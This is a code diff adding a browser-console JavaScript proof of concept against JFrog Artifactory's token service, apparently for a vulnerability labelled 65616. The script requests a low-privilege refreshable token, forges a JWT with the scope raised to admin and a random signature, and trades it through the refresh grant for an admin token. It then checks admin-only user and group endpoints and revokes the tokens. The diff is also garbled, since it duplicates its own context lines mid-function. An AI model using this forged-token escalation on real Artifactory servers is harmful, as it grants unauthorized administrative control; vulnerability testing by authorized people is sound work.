@@ -3,7 +3,247 @@
   const cmv = prompt("cmV token:");
   const username = prompt("JFrog username:");
   if (!cmv || !username) return;
+(async () => {
+  const out = {};
+  const cmv = prompt("cmV token:");
+  const username = prompt("JFrog username:");
+  if (!cmv || !username) return;
 
+  let lowAccess = null;
+  let lowRefresh = null;
+  let rotatedRefresh = null;
+  let adminAccess = null;
+  let lowJti = null;
+
+  const dec = (s) => {
+    s = s.replace(/-/g, "+").replace(/_/g, "/");
+    s += "=".repeat((4 - s.length % 4) % 4);
+    return JSON.parse(new TextDecoder().decode(
+      Uint8Array.from(atob(s), c => c.charCodeAt(0))
+    ));
+  };
+
+  const b64u = (bytes) =>
+    btoa(String.fromCharCode(...bytes))
+      .replace(/\+/g, "-")
+      .replace(/\//g, "_")
+      .replace(/=+$/, "");
+
+  const enc = (obj) =>
+    b64u(new TextEncoder().encode(JSON.stringify(obj)));
+
+  const call = async (url, opts = {}) => {
+    const res = await fetch(url, { credentials: "omit", ...opts });
+    const text = await res.text();
+    let body = {};
+    try { body = text ? JSON.parse(text) : {}; } catch {}
+    return { res, body };
+  };
+
+  const drop = async (res) => {
+    if (res.body) await res.body.cancel().catch(() => {});
+  };
+
+  try {
+    // 1) Refreshable, Artifactory-audience low-privilege token.
+    //    No audience parameter.
+    const initial = await call("/artifactory/api/security/token", {
+      method: "POST",
+      headers: {
+        "Accept": "application/json",
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Authorization": `Bearer ${cmv}`
+      },
+      body: new URLSearchParams({
+        grant_type: "client_credentials",
+        username,
+        scope: "applied-permissions/user",
+        expires_in: "120",
+        refreshable: "true"
+      })
+    });
+
+    out.initial_status = initial.res.status;
+    out.initial_errors = initial.body.errors;
+    lowAccess = initial.body.access_token;
+    lowRefresh = initial.body.refresh_token;
+
+    if (!initial.res.ok || !lowAccess || !lowRefresh) {
+      out.note = "No refreshable low-privilege token; 65616 cannot be tested with this credential.";
+      return out;
+    }
+
+    const [header, payload] = lowAccess.split(".");
+    const claims = dec(payload);
+    lowJti = claims.jti;
+
+    out.initial_claims = {
+      scp: claims.scp,
+      aud: claims.aud,
+      exp: claims.exp
+    };
+
+    // 2) Preserve header/kid/iss/aud/sub; elevate only scope.
+    claims.scp = "applied-permissions/admin";
+    claims.exp = Math.floor(Date.now() / 1000) + 60;
+
+    const forged = [
+      header,
+      enc(claims),
+      b64u(crypto.getRandomValues(new Uint8Array(256)))
+    ].join(".");
+
+    // 3) Refresh with the forged access token.
+    const refreshed = await call("/artifactory/api/security/token", {
+      method: "POST",
+      headers: {
+        "Accept": "application/json",
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      body: new URLSearchParams({
+        grant_type: "refresh_token",
+        refresh_token: lowRefresh,
+        access_token: forged
+      })
+    });
+
+    out.refresh_status = refreshed.res.status;
+    out.refresh_errors = refreshed.body.errors;
+    out.refresh_scope = refreshed.body.scope;
+
+    adminAccess = refreshed.body.access_token;
+    rotatedRefresh = refreshed.body.refresh_token || null;
+    out.admin_token_returned = typeof adminAccess === "string";
+
+    if (!adminAccess) return out;
+
+    let escalated = false;
+
+    try {
+      const ac = dec(adminAccess.split(".")[1]);
+      out.returned_claims = {
+        scp: ac.scp,
+        aud: ac.aud,
+        exp: ac.exp
+      };
+      escalated = Array.isArray(ac.scp)
+        ? ac.scp.includes("applied-permissions/admin")
+        : ac.scp === "applied-permissions/admin";
+    } catch {
+      out.returned_claims = "decode-failed";
+    }
+
+    // 4) Validate with Artifactory admin-only endpoints.
+    //    Access is expected to reject a jfrt-only audience.
+    const checks = {
+      artifactory_users: "/artifactory/api/security/users",
+      artifactory_groups: "/artifactory/api/security/groups",
+      access_users: "/access/api/v2/users?limit=1"
+    };
+
+    for (const [name, url] of Object.entries(checks)) {
+      try {
+        const res = await fetch(url, {
+          credentials: "omit",
+          headers: {
+            "Accept": "application/json",
+            "Authorization": `Bearer ${adminAccess}`
+          }
+        });
+        out[name] = res.status;
+        await drop(res);
+      } catch (e) {
+        out[name] = e.message;
+      }
+    }
+
+    out.scope_escalated = escalated;
+    out.vulnerable =
+      escalated &&
+      (out.artifactory_users === 200 || out.artifactory_groups === 200);
+    out.access_401_is_expected = out.access_users === 401;
+
+  } catch (e) {
+    out.error = e.message;
+  } finally {
+    const revoke = async (bearer, token) => {
+      if (!bearer || !token) return null;
+      try {
+        const res = await fetch("/artifactory/api/security/token/revoke", {
+          method: "POST",
+          credentials: "omit",
+          headers: {
+            "Accept": "application/json",
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Authorization": `Bearer ${bearer}`
+          },
+          body: new URLSearchParams({ token })
+        });
+        await drop(res);
+        return res.status;
+      } catch (e) {
+        return e.message;
+      }
+    };
+
+    const revokeAny = async (token) => {
+      if (!token) return null;
+      let last = null;
+      for (const bearer of [adminAccess, lowAccess]) {
+        if (!bearer) continue;
+        last = await revoke(bearer, token);
+        if (last === 200 || last === 204) return last;
+      }
+      return last;
+    };
+
+    const deleteByJti = async (bearer) => {
+      if (!bearer || !lowJti) return null;
+      try {
+        const res = await fetch(
+          `/access/api/v1/tokens/${encodeURIComponent(lowJti)}`,
+          {
+            method: "DELETE",
+            credentials: "omit",
+            headers: {
+              "Accept": "application/json",
+              "Authorization": `Bearer ${bearer}`
+            }
+          }
+        );
+        await drop(res);
+        return res.status;
+      } catch (e) {
+        return e.message;
+      }
+    };
+
+    out.cleanup_delete_by_jti_cmv = await deleteByJti(cmv);
+
+    if (
+      out.cleanup_delete_by_jti_cmv !== 200 &&
+      out.cleanup_delete_by_jti_cmv !== 204
+    ) {
+      out.cleanup_delete_by_jti_admin = await deleteByJti(adminAccess);
+    }
+
+    out.cleanup_access = await revokeAny(lowAccess);
+    out.cleanup_refresh = await revokeAny(lowRefresh);
+
+    if (rotatedRefresh) {
+      out.cleanup_rotated_refresh = await revokeAny(rotatedRefresh);
+    }
+
+    if (lowJti) {
+      out.cleanup_hint =
+        `If cleanup statuses are not 200/204, revoke token id ${lowJti} as admin.`;
+    }
+
+    console.table(out);
+  }
+
+  return out;
+})();
   let lowToken = null;
   let newTokenId = null;
 
